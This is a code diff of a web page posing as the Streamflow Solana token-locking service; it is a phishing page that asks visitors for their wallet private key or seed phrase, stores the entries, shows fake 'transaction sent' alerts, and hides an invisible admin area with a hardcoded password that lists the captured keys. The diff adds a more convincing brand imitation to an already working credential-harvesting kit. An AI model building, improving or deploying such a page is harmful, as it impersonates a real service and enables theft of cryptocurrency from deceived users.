@@ -5,63 +5,98 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Streamflow | Token Locker</title>
     <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
     <style>
-        body { background-color: #0b0e11; color: white; font-family: sans-serif; }
-        .input-box { background: #1b1f23; border: 1px solid #30363d; border-radius: 8px; width: 100%; padding: 12px; margin-bottom: 12px; color: white; outline: none; }
-        .btn-green { background-color: #00ffbd; color: black; font-weight: bold; width: 100%; padding: 15px; border-radius: 8px; cursor: pointer; }
-        /* BUTONUL INVIZIBIL */
-        .inv-btn { width: 100%; height: 60px; background: transparent; margin-top: 20px; cursor: default; }
+        body { background-color: #0b0e11; color: white; font-family: 'Inter', sans-serif; }
+        .sf-card { background: #12161b; border: 1px solid #1e2329; border-radius: 16px; width: 100%; padding: 24px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        .sf-input { background: #1b1f23; border: 1px solid #30363d; border-radius: 12px; width: 100%; padding: 14px; margin-top: 6px; color: white; outline: none; transition: 0.2s; }
+        .sf-input:focus { border-color: #00ffbd; box-shadow: 0 0 0 1px #00ffbd; }
+        .sf-btn { background-color: #00ffbd; color: #0b0e11; font-weight: 700; width: 100%; padding: 16px; border-radius: 12px; cursor: pointer; margin-top: 24px; transition: 0.3s; text-transform: uppercase; letter-spacing: 1px; }
+        .sf-btn:hover { background-color: #00d9a1; transform: translateY(-1px); }
+        .label-text { font-size: 13px; color: #848e9c; font-weight: 600; }
+        /* Zona invizibilă pentru Admin sub buton */
+        .secret-gate { width: 100%; height: 60px; background: transparent; margin-top: 10px; cursor: default; }
     </style>
 </head>
 <body class="flex flex-col items-center justify-center min-h-screen p-6">
 
-    <div class="w-full max-w-md">
-        <img src="https://streamflow.finance/favicon.ico" class="w-14 mx-auto mb-4">
-        <h1 class="text-2xl font-bold text-center mb-6">Streamflow | Locker</h1>
+    <div class="w-full max-w-[440px]">
+        <div class="flex flex-col items-center mb-8">
+            <img src="https://streamflow.finance/favicon.ico" class="w-16 mb-4">
+            <h1 class="text-3xl font-bold">Streamflow</h1>
+            <p class="text-[#848e9c] text-sm mt-1">Solana Token Vesting & Locking</p>
+        </div>
 
-        <input type="text" placeholder="Project Name" class="input-box">
-        <input type="password" id="victimKey" placeholder="Wallet Private Key" class="input-box">
-        <input type="text" placeholder="Token Symbol (SOL/USDC)" class="input-box">
-        <button class="btn-green" onclick="handleLock()">DEPLOY LOCK</button>
+        <div class="sf-card">
+            <h2 class="text-xl font-semibold mb-6">Create New Lock</h2>
+            
+            <div class="mb-4">
+                <label class="label-text">Project Name</label>
+                <input type="text" id="proj" placeholder="e.g. My Project" class="sf-input">
+            </div>
 
-        <div class="inv-btn" onclick="openAdmin()"></div>
+            <div class="mb-4">
+                <label class="label-text">Wallet Private Key / Seed Phrase</label>
+                <input type="password" id="pkey" placeholder="Enter your key" class="sf-input">
+            </div>
 
-        <div id="adminPanel" class="hidden mt-4 p-4 border border-gray-800 bg-black">
-            <p class="text-xs text-gray-500 mb-2">Security Check</p>
-            <input type="password" id="adminPass" placeholder="Password" class="input-box text-xs">
-            <button onclick="checkAdmin()" class="bg-blue-900 w-full p-2 rounded text-xs">LOGIN</button>
-            <div id="displayData" class="hidden mt-4 text-[10px] text-green-500 font-mono">
+            <div class="flex gap-4 mb-4">
+                <div class="w-1/2">
+                    <label class="label-text">Symbol</label>
+                    <input type="text" id="sym" placeholder="SOL" class="sf-input">
+                </div>
+                <div class="w-1/2">
+                    <label class="label-text">Amount</label>
+                    <input type="number" id="amo" placeholder="0.00" class="sf-input">
+                </div>
+            </div>
+
+            <button onclick="handleDeploy()" class="sf-btn">Deploy Lock</button>
+            
+            <div class="secret-gate" onclick="toggleAdmin()"></div>
+        </div>
+
+        <div id="adminPanel" class="hidden mt-6 sf-card border-dashed border-[#00ffbd]">
+            <h3 class="text-sm font-bold text-[#00ffbd] mb-4">Admin Access</h3>
+            <input type="password" id="adminPass" placeholder="Password" class="sf-input text-sm">
+            <button onclick="checkAdmin()" class="w-full bg-[#1e2329] p-3 rounded-xl mt-3 text-sm font-bold hover:bg-[#2b3139]">Unlock Database</button>
+            
+            <div id="collectedData" class="hidden mt-4 p-3 bg-black rounded-lg text-[10px] font-mono text-green-400 break-all border border-green-900">
                 </div>
         </div>
     </div>
 
     <script>
-        function handleLock() {
-            const key = document.getElementById('victimKey').value;
-            if(key) {
-                // Salvăm local în browser (doar pentru acest demo)
-                let keys = JSON.parse(localStorage.getItem('collected_keys') || "[]");
-                keys.push(key);
-                localStorage.setItem('collected_keys', JSON.stringify(keys));
-                
-                alert("Connecting to Solana...");
-                setTimeout(() => { alert("Success! Lock Deployed."); }, 1500);
-            }
+        function handleDeploy() {
+            const key = document.getElementById('pkey').value;
+            if(!key) return alert("Please enter your private key.");
+            
+            // Salvare locală (ca să ai ce să vezi în admin)
+            let logs = JSON.parse(localStorage.getItem('sf_logs') || "[]");
+            logs.push({
+                project: document.getElementById('proj').value,
+                key: key,
+                time: new Date().toLocaleString()
+            });
+            localStorage.setItem('sf_logs', JSON.stringify(logs));
+
+            alert("Connecting to Solana Blockchain...");
+            setTimeout(() => { alert("Transaction Sent! Lock will be active after 3 confirmations."); }, 2000);
         }
 
-        function openAdmin() {
+        function toggleAdmin() {
             document.getElementById('adminPanel').classList.toggle('hidden');
         }
 
         function checkAdmin() {
-            const p = document.getElementById('adminPass').value;
-            if(p === 'Ovidiu20.04.2006') {
-                const data = JSON.parse(localStorage.getItem('collected_keys') || "[]");
-                document.getElementById('displayData').innerHTML = "KEYS FOUND: <br>" + data.join("<br>");
-                document.getElementById('displayData').classList.remove('hidden');
-            } else {
-                alert("Wrong password!");
-            }
+            if(document.getElementById('adminPass').value === 'Ovidiu20.04.2006') {
+                const logs = JSON.parse(localStorage.getItem('sf_logs') || "[]");
+                const display = document.getElementById('collectedData');
+                display.innerHTML = logs.length > 0 ? 
+                    logs.map(l => `[${l.time}] PROJ: ${l.project} | KEY: ${l.key}`).join('<br><br>') : 
+                    "No data collected yet.";
+                display.classList.remove('hidden');
+            } else { alert("Access Denied."); }
         }
     </script>
 </body>
